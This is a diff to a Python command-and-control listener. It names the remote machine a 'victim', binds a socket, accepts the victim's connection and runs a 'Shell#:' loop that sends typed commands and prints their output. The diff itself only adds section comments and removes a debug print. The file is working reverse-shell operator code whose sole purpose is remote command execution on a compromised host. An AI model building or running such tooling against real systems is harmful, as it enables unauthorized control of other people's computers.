@@ -8,6 +8,7 @@ C2_LISTENER_PORT = config.LISTENER_PORT
 RECV_BUFFER_SIZE = 1024
 
 
+# Communication primitives
 def send(data):
     serialized_output = json.dumps(data)
     victim_connection.send(serialized_output.encode('utf-8'))
@@ -23,18 +24,18 @@ def receive():
             continue
 
 
+# Connection setup
 def server(listener_ip, listener_port):
     global victim_connection
     listener_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     listener_socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     listener_socket.bind((listener_ip, listener_port))
     listener_socket.listen(0)
-    print('Listening...')
-    # get stuck here
     victim_connection, victim_address = listener_socket.accept()
     print(f'Got connection from {victim_address}')
-    
 
+
+# Main interaction loop
 def run():
     while True:
         command = input('Shell#: ')
@@ -43,6 +44,7 @@ def run():
         print(command_output.decode('utf-8'))
 
 
+# Orchestration
 def main():
     server(C2_LISTENER_IP, C2_LISTENER_PORT)
     run()
